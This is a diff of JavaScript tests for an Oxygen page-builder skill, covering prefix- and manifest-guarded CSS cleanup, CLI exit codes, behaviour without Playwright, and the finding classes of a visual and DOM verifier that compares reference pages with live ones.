+          if (input.collections) list = list.filter((s) => input.collections.includes(s.collection));
+          if (input.search) list = list.filter((s) => s.name.toLowerCase().includes(input.search.toLowerCase()));
+          if (input.ids) list = list.filter((s) => input.ids.includes(s.id));
+          return { selectors: list };
+        }
+        if (ab === 'oxygen/get-css-variables') {
+          let list = liveVars;
+          if (input.collections) list = list.filter((v) => input.collections.includes(v.collection));
+          if (input.search) list = list.filter((v) => v.cssVariableName.toLowerCase().includes(input.search.toLowerCase()));
+          if (input.ids) list = list.filter((v) => input.ids.includes(v.id));
+          return { variables: list };
+        }
+        if (ab === 'oxygen/delete-css-selectors') {
+          liveSelectors = liveSelectors.filter((s) => !input.ids.includes(s.id));
+          return { success: true, deleted: input.ids };
+        }
+        if (ab === 'oxygen/delete-css-variables') {
+          liveVars = liveVars.filter((v) => !input.ids.includes(v.id));
+          return { success: true, deleted: input.ids };
+        }
+        if (ab === 'oxygen/get-post-tree') {
+          if (input.post_id === 700) {
+            return {
+              root: {
+                id: 1,
+                children: [
+                  {
+                    id: 10,
+                    data: {
+                      properties: {
+                        settings: {
+                          advanced: {
+                            attributes: [
+                              { name: 'data-oxy-skill-prefix', value: 'lp-' },
+                              { name: 'data-oxy-skill-collection', value: 'lp' },
+                            ],
+                          },
+                        },
+                      },
+                    },
+                  },
+                ],
+              },
+            };
+          }
+          return { root: { id: 1, children: [{ id: 11, data: { properties: {} } }] } };
+        }
+        if (ab === 'oxygen/change-post-status') {
+          trashed.push(input.post_id);
+          return { success: true, status: 'trash' };
+        }
+        throw new Error(`Unexpected ability ${ab}`);
+      };
+
+      // 1. Prefix-only cleanup of lp- when lp-home- exists MUST REFUSE (even on dry-run and even with --force-prefix!)
+      await assert.rejects(
+        () => cleanup.cleanup({ prefix: 'lp-', dryRun: true, cfg: dummyCfg, runAbility: mockRun }),
+        /belong to another registered page prefix or collection/
+      );
+      await assert.rejects(
+        () => cleanup.cleanup({ prefix: 'lp-', forcePrefix: true, cfg: dummyCfg, runAbility: mockRun }),
+        /belong to another registered page prefix or collection/
+      );
+
+      // 2. Prefix-only cleanup of non-colliding lp-home- without --force-prefix: dry-run lists names, actual delete refused!
+      const dryHome = await cleanup.cleanup({ prefix: 'lp-home-', dryRun: true, cfg: dummyCfg, runAbility: mockRun });
+      assert.strictEqual(dryHome.dry_run, true);
+      assert.strictEqual(dryHome.requires_force_prefix, true);
+      assert.deepStrictEqual(dryHome.matched_selector_names, ['lp-home-page', 'lp-home-hero']);
+      assert.deepStrictEqual(dryHome.matched_variable_names, ['--lp-home-accent']);
+
+      await assert.rejects(
+        () => cleanup.cleanup({ prefix: 'lp-home-', dryRun: false, forcePrefix: false, cfg: dummyCfg, runAbility: mockRun }),
+        /Refused prefix-only cleanup/
+      );
+
+      // 3. Unmarked post 701 MUST be refused without --force
+      await assert.rejects(
+        () => cleanup.cleanup({ postIds: [701], cfg: dummyCfg, runAbility: mockRun }),
+        /no "data-oxy-skill-prefix" marker/
+      );
+
+      // 4. Marked post 700 dry-run lists exact names in collection "lp" only (including @keyframes), and real run deletes ONLY lp-* (leaving lp-home-* intact!)
+      const dryLp = await cleanup.cleanup({ postIds: [700], dryRun: true, cfg: dummyCfg, runAbility: mockRun });
+      assert.deepStrictEqual(dryLp.matched_selector_names, ['lp-page', 'lp-card', 'lp-card > &:hover', '@keyframes lpFade']);
+      assert.deepStrictEqual(dryLp.matched_variable_names, ['--lp-accent']);
+
+      const delLp = await cleanup.cleanup({ postIds: [700], cfg: dummyCfg, runAbility: mockRun });
+      assert.strictEqual(delLp.success, true);
+      assert.strictEqual(delLp.remaining_selectors, 0);
+      assert.strictEqual(delLp.remaining_variables, 0);
+      assert.deepStrictEqual(trashed, [700]);
+      // lp-home-* MUST still be completely untouched!
+      assert.deepStrictEqual(liveSelectors.map((s) => s.name), ['lp-home-page', 'lp-home-hero']);
+      assert.deepStrictEqual(liveVars.map((v) => v.cssVariableName), ['lp-home-accent']);
+
+      // 5. Manifest-based cleanup deletes lp-home-* cleanly
+      const manifestFile = path.join(tmp, 'home-build.json');
+      fs.writeFileSync(
+        manifestFile,
+        JSON.stringify({
+          post_id: 702,
+          prefix: 'lp-home-',
+          collection: 'lp-home',
+          variables_collection: 'lp-home',
+          manifest: {
+            collection: 'lp-home',
+            variables_collection: 'lp-home',
+            selectors: [{ id: 's3', name: 'lp-home-page' }, { id: 's4', name: 'lp-home-hero' }],
+            variables: [{ id: 'v2', name: 'lp-home-accent' }],
+          },
+        }),
+        'utf8'
+      );
+      const delHome = await cleanup.cleanup({ manifestPath: manifestFile, force: true, cfg: dummyCfg, runAbility: mockRun });
+      assert.strictEqual(delHome.success, true);
+      assert.strictEqual(liveSelectors.length, 0);
+      assert.strictEqual(liveVars.length, 0);
+    });
+
+    console.log('\n7. run.cjs exit codes, verify-crash state preservation, and missing-Playwright handling');
+
+    await test('run.cjs exit codes (0/1/2/3) and post_id/url emitted even when verify crashes after build', async () => {
+      assert.strictEqual(runner.exitCodeForVerdict('pass'), 0);
+      assert.strictEqual(runner.exitCodeForVerdict('built'), 0);
+      assert.strictEqual(runner.exitCodeForVerdict('fail'), 1);
+      assert.strictEqual(runner.exitCodeForVerdict('inconclusive'), 2);
+      assert.strictEqual(runner.exitCodeForVerdict('error'), 3);
+
+      // CLI invalid args -> exit 3 (not 2)
+      const badRun = spawnSync(process.execPath, [path.join(SCRIPTS_DIR, 'run.cjs'), 'ref.html', '--prefix', 'lp-'], { encoding: 'utf8' });
+      assert.strictEqual(badRun.status, 3, `expected exit 3 on CLI error, got ${badRun.status}`);
+
+      // Post-build verify crash: runPipeline MUST preserve post_id and url with verdict: "error"
+      const runOutDir = path.join(tmp, 'run-crash-out');
+      fs.mkdirSync(runOutDir, { recursive: true });
+      const { result } = await runner.runPipeline({
+        input: refFile,
+        prefix: 'rc-',
+        title: 'Crash Test',
+        outDir: runOutDir,
+        breakpointsFile: null,
+        mode: 'auto',
+        patchFiles: [],
+        skipConvert: false,
+        status: 'publish',
+        postType: 'page',
+        widths: [1440],
+        extraWidths: [],
+        pixelThresholdPct: 2.0,
+        heightThresholdPct: 2.0,
+        verify: true,
+        pruneStale: true,
+        cfg: { url: 'https://mock.test', user: 'u', password: 'p', insecure: false },
+        runAbility: async () => ({ breakpoints: convert.DEFAULT_BREAKPOINTS }),
+        convertFn: async () => ({
+          report: {
+            prefix: 'rc-',
+            collection: 'rc',
+            mode: 'preserve',
+            breakpoint_remaps: [],
+            non_native_notes: [],
+            removed_active_content: [],
+            local_assets: [],
+          },
+        }),
+        buildFn: async () => ({
+          success: true,
+          post_id: 9876,
+          url: 'https://mock.test/crash-test/',
+          status: 'publish',
+          prefix: 'rc-',
+          collection: 'rc',
+          warnings: [],
+        }),
+        verifyFn: async () => {
+          throw new Error('Simulated Chromium launch crash');
+        },
+      });
+      assert.strictEqual(result.verdict, 'error');
+      assert.strictEqual(result.post_id, 9876);
+      assert.strictEqual(result.url, 'https://mock.test/crash-test/');
+      assert(result.error.includes('Simulated Chromium launch crash'));
+      assert.strictEqual(runner.exitCodeForVerdict(result.verdict), 3);
+    });
+
+    await test('Standalone copy without Playwright: --help exits 0 and missing Playwright prints single-line error with no stack trace', () => {
+      // Copy skills/oxygen-builder outside the repo (in /tmp) where no node_modules/playwright exists
+      const isolated = makeTempDir('oxy-no-pw-');
+      try {
+        const dst = path.join(isolated, 'oxygen-builder');
+        fs.cpSync(SKILL_DIR, dst, { recursive: true });
+        const env = { ...process.env, NODE_PATH: '' };
+        delete env.NODE_PATH;
+
+        for (const script of ['run.cjs', 'convert.cjs', 'verify.cjs', 'build.cjs', 'cleanup.cjs', 'oxy.cjs']) {
+          const h = spawnSync(process.execPath, [path.join(dst, 'scripts', script), '--help'], {
+            cwd: isolated,
+            env,
+            encoding: 'utf8',
+          });
+          assert.strictEqual(h.status, 0, `${script} --help must exit 0 without Playwright; stderr: ${h.stderr}`);
+        }
+
+        // Running verify.cjs without Playwright must give a clean single-line error (no stack trace) and exit 3
+        const dummyRef = writeHtml(isolated, 'a.html', '<html><body><p>A</p></body></html>');
+        const vRun = spawnSync(process.execPath, [path.join(dst, 'scripts', 'verify.cjs'), dummyRef, dummyRef, '--offline'], {
+          cwd: isolated,
+          env,
+          encoding: 'utf8',
+        });
+        assert.strictEqual(vRun.status, 3, `verify.cjs without Playwright should exit 3, got ${vRun.status}`);
+        const errLines = vRun.stderr.trim().split(/\r?\n/).filter(Boolean);
+        assert.strictEqual(errLines.length, 1, `expected single-line error (no stack trace), got:\n${vRun.stderr}`);
+        assert(errLines[0].includes('Playwright is not installed') && errLines[0].includes('npm i playwright'));
+
+        // Same for convert.cjs without Playwright
+        const cRun = spawnSync(process.execPath, [path.join(dst, 'scripts', 'convert.cjs'), dummyRef, '--prefix', 'np-', '--offline'], {
+          cwd: isolated,
+          env,
+          encoding: 'utf8',
+        });
+        assert.notStrictEqual(cRun.status, 0);
+        const cErrLines = cRun.stderr.trim().split(/\r?\n/).filter(Boolean);
+        assert.strictEqual(cErrLines.length, 1, `expected single-line error from convert.cjs, got:\n${cRun.stderr}`);
+        assert(cErrLines[0].includes('Playwright is not installed'));
+
+        // Standalone copy WITH NODE_PATH pointing to playwright works end-to-end outside the repo
+        const envWithPw = { ...process.env, NODE_PATH: path.join(REPO_ROOT, 'node_modules') };
+        const convOut = path.join(isolated, 'conv-out');
+        const cOk = spawnSync(process.execPath, [path.join(dst, 'scripts', 'convert.cjs'), dummyRef, '--prefix', 'st-', '--out', convOut, '--offline'], {
+          cwd: isolated,
+          env: envWithPw,
+          encoding: 'utf8',
+        });
+        assert.strictEqual(cOk.status, 0, `standalone convert.cjs failed: ${cOk.stderr}`);
+        assert(fs.existsSync(path.join(convOut, 'fragment.html')));
+        assert(fs.existsSync(path.join(convOut, 'report.json')));
+
+        const vOk = spawnSync(process.execPath, [path.join(dst, 'scripts', 'verify.cjs'), dummyRef, dummyRef, '--widths', '1440', '--offline'], {
+          cwd: isolated,
+          env: envWithPw,
+          encoding: 'utf8',
+        });
+        assert.strictEqual(vOk.status, 0, `standalone verify.cjs failed: ${vOk.stderr}`);
+        assert.strictEqual(JSON.parse(vOk.stdout).verdict, 'pass');
+      } finally {
+        fs.rmSync(isolated, { recursive: true, force: true });
+      }
+    });
+
+    console.log('\n8. Complete verifier finding-class coverage');
+
+    const vRichHtml = (ov = {}) => `<!doctype html><html><head><meta charset="utf-8"><style>
+      * { box-sizing: border-box; margin: 0; padding: 0; }
+      body { font-family: Arial, sans-serif; color: #0f172a; background: #fff; padding: 24px; }
+      section { padding: 16px 0; }
+      h1 { font-size: ${ov.h1Size || '32px'}; font-weight: ${ov.h1Weight || '700'}; text-align: ${ov.h1Align || 'left'}; text-transform: ${ov.h1Transform || 'none'}; margin-bottom: 12px; }
+      .panel { background: ${ov.panelBg || '#e2e8f0'}; padding: ${ov.panelPad || '16px'}; border: ${ov.panelBorder || '2px solid #334155'}; height: ${ov.panelHeight || '120px'}; }
+      .grid { display: grid; grid-template-columns: ${ov.gridCols || 'repeat(3, 1fr)'}; gap: 12px; }
+      .card { background: #cbd5e1; height: 60px; padding: 8px; }
+      @media (max-width: ${ov.bp || 767}px) { .grid { grid-template-columns: 1fr; } }
+      ${ov.extraCss || ''}
+    </style></head><body>${ov.wrapOpen || '<main id="oxy-main"><div>'}
+      <section>
+        <h1 title="${ov.h1Title !== undefined ? ov.h1Title : 'Main Title'}" aria-label="${ov.h1Aria !== undefined ? ov.h1Aria : 'Hero Heading'}">Build Faster</h1>
+        <p>${ov.longText || 'Our enterprise plan includes unlimited seats, priority support and a 99.9% uptime SLA for all regions.'}</p>
+        <nav>
+          <a href="#details">Details</a>
+          ${ov.dropLink ? '' : '<a href="/docs">Docs</a>'}
+        </nav>
+      </section>
+      ${ov.splitSection ? '</div><div>' : ''}
+      <section ${ov.dropAnchor ? '' : 'id="details"'}>
+        <div class="panel">${ov.panelText || 'Panel text'}</div>
+        <div class="grid"><div class="card">A</div><div class="card">B</div><div class="card">C</div></div>
+        ${ov.dropImg ? '' : `<img alt="${ov.alt !== undefined ? ov.alt : 'Team photo'}" title="${ov.imgTitle !== undefined ? ov.imgTitle : 'Photo'}" width="${ov.imgW !== undefined ? ov.imgW : 40}" height="40" style="${ov.imgStyle || ''}" src="${ov.imgSrc !== undefined ? ov.imgSrc : SVG_LOGO_BLUE}">`}
+        ${ov.extraNode || ''}
+      </section>
+    ${ov.wrapClose || '</div></main>'}</body></html>`;
+
+    const vRichRef = writeHtml(tmp, 'vr-ref.html', vRichHtml({ wrapOpen: '', wrapClose: '' }));
+
+    await test('verify.cjs catches hidden img (display:none, visibility:hidden, zero width), missing_image, image_not_loaded, alt_mismatch', async () => {
+      for (const [label, ov] of [
+        ['display:none', { imgStyle: 'display:none' }],
+        ['visibility:hidden', { imgStyle: 'visibility:hidden' }],
+        ['zero-width', { imgW: 0 }],
+      ]) {
+        const f = writeHtml(tmp, `vr-hid-${label}.html`, vRichHtml(ov));
+        const r = await verify.verifyPages({ reference: vRichRef, live: f, widths: [1440], pixelThresholdPct: 2, heightThresholdPct: 2, hideSelectors: [], offline: true });
+        assert.strictEqual(r.verdict, 'fail', `${label} hidden img must fail`);
+        assert(r.findings.some((x) => x.kind === 'visibility_mismatch' && x.property === 'img.visibility'), `${label}: expected img.visibility finding`);
+      }
+
+      const fMissing = writeHtml(tmp, 'vr-miss-img.html', vRichHtml({ dropImg: true }));
+      const rMiss = await verify.verifyPages({ reference: vRichRef, live: fMissing, widths: [1440], pixelThresholdPct: 2, heightThresholdPct: 2, hideSelectors: [], offline: true });
+      assert.strictEqual(rMiss.verdict, 'fail');
+      assert(rMiss.findings.some((x) => x.kind === 'missing_image'));
+
+      const fBroken = writeHtml(tmp, 'vr-broken-img.html', vRichHtml({ imgSrc: 'img/does-not-exist.png' }));
+      const rBroken = await verify.verifyPages({ reference: vRichRef, live: fBroken, widths: [1440], pixelThresholdPct: 2, heightThresholdPct: 2, hideSelectors: [], offline: true });
+      assert.strictEqual(rBroken.verdict, 'fail');
+      assert(rBroken.findings.some((x) => x.kind === 'image_not_loaded'));
+
+      const fAlt = writeHtml(tmp, 'vr-alt.html', vRichHtml({ alt: 'IMAGE' }));
+      const rAlt = await verify.verifyPages({ reference: vRichRef, live: fAlt, widths: [1440], pixelThresholdPct: 2, heightThresholdPct: 2, hideSelectors: [], offline: true });
+      assert.strictEqual(rAlt.verdict, 'fail');
+      assert(rAlt.findings.some((x) => x.kind === 'alt_mismatch' && x.severity === 'blocker'));
+    });
+
+    await test('verify.cjs reports changed title/aria-label as non-blocker a11y (verdict stays pass)', async () => {
+      const fA11y = writeHtml(tmp, 'vr-a11y.html', vRichHtml({ h1Title: 'Other Title', h1Aria: 'Other Aria', imgTitle: 'Other Photo' }));
+      const rA11y = await verify.verifyPages({ reference: vRichRef, live: fA11y, widths: [1440], pixelThresholdPct: 2, heightThresholdPct: 2, hideSelectors: [], offline: true });
+      assert.strictEqual(rA11y.verdict, 'pass', `a11y title/aria-label diffs must be non-blocking: ${JSON.stringify(rA11y.findings)}`);
+      assert(rA11y.summary.a11y >= 2);
+      assert(rA11y.findings.some((x) => x.severity === 'a11y' && x.property === 'title'));
+      assert(rA11y.findings.some((x) => x.severity === 'a11y' && x.property === 'aria-label'));
+    });
+
+    await test('verify.cjs catches extra_text, missing_link, dead #anchor, text visibility_mismatch, multi-section root, and long-text diff window', async () => {
+      const fExtra = writeHtml(tmp, 'vr-extra.html', vRichHtml({ extraNode: '<p>Lorem ipsum TODO placeholder</p>' }));
+      const rExtra = await verify.verifyPages({ reference: vRichRef, live: fExtra, widths: [1440], pixelThresholdPct: 2, heightThresholdPct: 2, hideSelectors: [], offline: true });
+      assert.strictEqual(rExtra.verdict, 'fail');
+      assert(rExtra.findings.some((x) => x.kind === 'extra_text' && x.severity === 'blocker'));
+      assert.strictEqual(rExtra.summary.warnings, 0, 'unrelated extra_text must not trigger bogus breakpoint_shift warnings');
+
+      const fMissLink = writeHtml(tmp, 'vr-miss-link.html', vRichHtml({ dropLink: true }));
+      const rMissLink = await verify.verifyPages({ reference: vRichRef, live: fMissLink, widths: [1440], pixelThresholdPct: 2, heightThresholdPct: 2, hideSelectors: [], offline: true });
+      assert.strictEqual(rMissLink.verdict, 'fail');
+      assert(rMissLink.findings.some((x) => x.kind === 'missing_link'));
+
+      const fDeadAnchor = writeHtml(tmp, 'vr-dead-anchor.html', vRichHtml({ dropAnchor: true }));
+      const rDeadAnchor = await verify.verifyPages({ reference: vRichRef, live: fDeadAnchor, widths: [1440], pixelThresholdPct: 2, heightThresholdPct: 2, hideSelectors: [], offline: true });
+      assert.strictEqual(rDeadAnchor.verdict, 'fail');
+      assert(rDeadAnchor.findings.some((x) => x.kind === 'href_mismatch' && x.live.includes('missing target id')));
+
+      const fVis = writeHtml(tmp, 'vr-vis.html', vRichHtml({ extraCss: '.panel { display: none; }' }));
+      const rVis = await verify.verifyPages({ reference: vRichRef, live: fVis, widths: [1440], pixelThresholdPct: 100, heightThresholdPct: 100, hideSelectors: [], offline: true });
+      assert.strictEqual(rVis.verdict, 'fail');
+      assert(rVis.findings.some((x) => x.kind === 'visibility_mismatch' && x.property === 'display'));
+
+      // Multi-section root + typo in section 2 must locate the text_mismatch instead of calling section 2 missing
+      const fSplit = writeHtml(tmp, 'vr-split.html', vRichHtml({ splitSection: true, panelText: 'Changed Panel' }));
+      const rSplit = await verify.verifyPages({ reference: vRichRef, live: fSplit, widths: [1440], pixelThresholdPct: 2, heightThresholdPct: 2, hideSelectors: [], offline: true });
+      assert.strictEqual(rSplit.verdict, 'fail');
+      const tm = rSplit.findings.find((x) => x.kind === 'text_mismatch' && x.ref === 'Panel text' && x.live === 'Changed Panel');
+      assert(tm, `expected exact text_mismatch in section 2; got: ${JSON.stringify(rSplit.findings)}`);
+
+      // Long-text diff window must reveal 99.9% vs 95.0% in compact output
+      const fTypo = writeHtml(tmp, 'vr-typo.html', vRichHtml({
+        longText: 'Our enterprise plan includes unlimited seats, priority support and a 95.0% uptime SLA for all regions.',
+      }));
+      const rTypo = await verify.verifyPages({ reference: vRichRef, live: fTypo, widths: [1440], pixelThresholdPct: 2, heightThresholdPct: 2, hideSelectors: [], offline: true });
+      assert.strictEqual(rTypo.verdict, 'fail');
+      const cTypo = verify.buildCompactVerdict(rTypo);
+      const tf = cTypo.findings.find((x) => x.kind === 'text_mismatch');
+      assert(tf && tf.ref.includes('99.9%') && tf.live.includes('95.0%'), `compact diff window must show differing part; got ${JSON.stringify(tf)}`);
+    });
+
+    await test('verify.cjs catches pixel_mismatch, height_mismatch, and all style_mismatch properties (bg, size, weight, align, transform, border, padding, grid)', async () => {
+      const fStyles = writeHtml(tmp, 'vr-styles.html', vRichHtml({
+        h1Size: '20px',
+        h1Weight: '400',
+        h1Align: 'center',
+        h1Transform: 'uppercase',
+        panelBg: '#1d4ed8',
+        panelPad: '40px',
+        panelBorder: '6px solid #dc2626',
+        panelHeight: '900px',
+        gridCols: 'repeat(2, 1fr)',
+      }));
+      const r = await verify.verifyPages({ reference: vRichRef, live: fStyles, widths: [1440], pixelThresholdPct: 2, heightThresholdPct: 2, hideSelectors: [], offline: true });
+      assert.strictEqual(r.verdict, 'fail');
+      assert(r.summary.style_findings >= 8);
+      assert(r.summary.first_failure, 'first_failure must be populated on fail');
+      const props = new Set(r.findings.map((f) => `${f.kind}:${f.property}`));
+      for (const expected of [
+        'pixel_mismatch:pixels',
+        'height_mismatch:height',
+        'style_mismatch:background-color',
+        'style_mismatch:font-size',
+        'style_mismatch:font-weight',
+        'style_mismatch:text-align',
+        'style_mismatch:text-transform',
+        'style_mismatch:border-top-width',
+        'style_mismatch:padding-top',
+        'style_mismatch:grid-template-columns',
+      ]) {
+        assert(props.has(expected), `missing expected finding ${expected}; got: ${[...props].join(', ')}`);
+      }
+      // Border color diff when border width matches
+      const fBorderCol = writeHtml(tmp, 'vr-bcol.html', vRichHtml({ panelBorder: '2px solid #dc2626' }));
+      const rBc = await verify.verifyPages({ reference: vRichRef, live: fBorderCol, widths: [1440], pixelThresholdPct: 100, heightThresholdPct: 100, hideSelectors: [], offline: true });
+      assert(rBc.findings.some((f) => f.kind === 'style_mismatch' && f.property === 'border-top-color'));
+    });
+
+    await test('verify.cjs breakpoint probing without --report (warn vs <=1px info), clean remap info, selectBreakpointProbes cap, and compact width budgeting', async () => {
+      // Unit test selectBreakpointProbes: dedupes, skips gate widths, caps ref CSS auto probes at 12
+      const manyBoundaries = Array.from({ length: 15 }, (_, idx) => ({
+        query: `(max-width: ${500 + idx * 30}px)`,
+        kind: 'max',
+        value: 500 + idx * 30,
+        probes: [500 + idx * 30, 501 + idx * 30],
+      }));
+      const sel = verify.selectBreakpointProbes([], manyBoundaries, [1440, 1100, 900, 600, 390], 12);
+      assert.strictEqual(sel.probes.length, 12, 'ref CSS auto probes must cap at 12');
+      assert(!sel.probes.some((p) => [1440, 1100, 900, 600, 390].includes(p.width)));
+
+      // Without --report: 767 -> 700 shift detected as warn
+      const fBpWarn = writeHtml(tmp, 'vr-bp-warn.html', vRichHtml({ bp: 700 }));
+      const rBpWarn = await verify.verifyPages({ reference: vRichRef, live: fBpWarn, widths: [1440, 900, 600], pixelThresholdPct: 2, heightThresholdPct: 2, hideSelectors: [], offline: true });
+      assert.strictEqual(rBpWarn.verdict, 'pass');
+      assert.strictEqual(rBpWarn.summary.warnings, 1);
+      assert(rBpWarn.findings.some((f) => f.kind === 'breakpoint_shift' && f.severity === 'warn' && f.widths.includes(767)));
+
+      // Without --report: 767 -> 766 (<=1px shift) classified as info (0 warnings)
+      const fBpInfo = writeHtml(tmp, 'vr-bp-info.html', vRichHtml({ bp: 766 }));
+      const rBpInfo = await verify.verifyPages({ reference: vRichRef, live: fBpInfo, widths: [1440, 900, 600], pixelThresholdPct: 2, heightThresholdPct: 2, hideSelectors: [], offline: true });
+      assert.strictEqual(rBpInfo.verdict, 'pass');
+      assert.strictEqual(rBpInfo.summary.warnings, 0, `<=1px shift must be info, not warn: ${JSON.stringify(rBpInfo.findings)}`);
+      assert(rBpInfo.summary.info >= 1 && rBpInfo.findings.some((f) => f.kind === 'breakpoint_shift' && f.severity === 'info'));
+
+      // With --report: a remap that had NO difference still emits an explicit "probed, no difference" info entry
+      const cleanRemapReport = path.join(tmp, 'clean-remap.json');
+      fs.writeFileSync(
+        cleanRemapReport,
+        JSON.stringify({
+          breakpoint_remaps: [
+            {
+              original_query: '(max-width: 860px)',
+              oxygen_breakpoint: 'breakpoint_phone_landscape',
+              oxygen_media_query: '@media (max-width: 767px)',
+              diff_range_px: [768, 860],
+              probe_width: 814,
+            },
+          ],
+        }),
+        'utf8'
+      );
+      const fSame = writeHtml(tmp, 'vr-same.html', vRichHtml());
+      const rCleanRemap = await verify.verifyPages({
+        reference: vRichRef,
+        live: fSame,
+        widths: [1440, 600],
+        reportPath: cleanRemapReport,
+        pixelThresholdPct: 2,
+        heightThresholdPct: 2,
+        hideSelectors: [],
+        offline: true,
+      });
+      assert.strictEqual(rCleanRemap.verdict, 'pass');
+      assert(
+        rCleanRemap.findings.some((f) => f.kind === 'breakpoint_shift' && f.severity === 'info' && f.live.includes('probed, no difference')),
+        `expected explicit probed-no-difference entry; got: ${JSON.stringify(rCleanRemap.findings)}`
+      );
+
+      // Compact output budgeting: 17 explicit widths + 30 findings stays <= 2048B and NEVER crowds out findings to 1!
+      const bigWidths = {};
+      for (let i = 0; i < 17; i += 1) {
+        bigWidths[String(400 + i * 60)] = { pass: i > 0, px_pct: i === 0 ? 5.2 : 0.1, ht_pct: 0, ht_px: 0, overflow: false };
+      }
+      const bigFindings = Array.from({ length: 30 }, (_, i) => ({
+        severity: i < 5 ? 'blocker' : 'visual',
+        kind: i < 5 ? 'text_mismatch' : 'style_mismatch',
+        widths: [1440],
+        selector: `section > p:nth-of-type(${i + 1})`,
+        oxygen_node_id: 100 + i,
+        property: 'color',
+        ref: 'rgb(0,0,0)',
+        live: 'rgb(255,0,0)',
+      }));
+      const bigCompact = verify.buildCompactVerdict({
+        verdict: 'fail',
+        summary: { gate_widths_passed: 16, gate_widths_total: 17, max_pixel_mismatch_pct: 5.2, max_height_diff_pct: 0, blockers: 5, style_findings: 25, warnings: 0, info: 0, a11y: 0, findings_count: 30, first_failure: 'text_mismatch' },
+        widths: bigWidths,
+        findings: bigFindings,
+      });
+      assert(Buffer.byteLength(JSON.stringify(bigCompact), 'utf8') <= verify.COMPACT_BYTE_LIMIT);
+      assert(bigCompact.findings.length >= 5, `widths must not crowd out findings; only kept ${bigCompact.findings.length}`);
+      assert(bigCompact.widths['400'] && bigCompact.widths['400'].pass === false, 'failing width must be prioritized');
+      assert(bigCompact.truncated_widths > 0);
+    });
+
+    await test('verify.cjs returns inconclusive on HTTP >= 400 and on empty Oxygen content root', async () => {
+      // 1. Empty content root (even with tall body/pageHeight) -> inconclusive
+      const fEmptyRoot = writeHtml(tmp, 'vr-empty-root.html', `<!doctype html><html><head><style>
+        body { min-height: 900px; background: #fff; }
+      </style></head><body><main id="oxy-main"></main></body></html>`);
+      const rEmpty = await verify.verifyPages({
+        reference: vRichRef,
+        live: fEmptyRoot,
+        widths: [1440],
+        pixelThresholdPct: 2,
+        heightThresholdPct: 2,
+        hideSelectors: [],
+        offline: true,
+      });
+      assert.strictEqual(rEmpty.verdict, 'inconclusive', `empty Oxygen root must be inconclusive; got ${rEmpty.verdict}`);
+
+      // 2. Local HTTP 404 server -> inconclusive + CLI exit code 2 (use async spawn so server event loop isn't blocked!)
+      const srv = http.createServer((_req, res) => {
+        res.writeHead(404, { 'Content-Type': 'text/plain' });
+        res.end('Not found');
+      });
+      await new Promise((resolve) => srv.listen(0, '127.0.0.1', resolve));
+      const { port } = srv.address();
+      try {
+        const cli404 = await new Promise((resolve, reject) => {
+          const child = spawn(
+            process.execPath,
+            [path.join(SCRIPTS_DIR, 'verify.cjs'), vRichRef, `http://127.0.0.1:${port}/missing`, '--widths', '1440'],
+            { stdio: ['ignore', 'pipe', 'pipe'] }
+          );
+          let stdout = '';
+          let stderr = '';
+          child.stdout.on('data', (c) => { stdout += c; });
+          child.stderr.on('data', (c) => { stderr += c; });
+          child.on('error', reject);
+          child.on('close', (code) => resolve({ status: code, stdout, stderr }));
+        });
+        assert.strictEqual(cli404.status, 2, `HTTP 404 should exit 2 (inconclusive), got ${cli404.status}; stderr=${cli404.stderr}`);
+        const parsed = JSON.parse(cli404.stdout);
+        assert.strictEqual(parsed.verdict, 'inconclusive');
+        assert(parsed.reason.includes('HTTP 404'), `expected HTTP 404 in reason; got: ${parsed.reason}`);
+      } finally {
+        await new Promise((resolve) => srv.close(resolve));
+      }
     });
   } finally {
     fs.rmSync(tmp, { recursive: true, force: true });
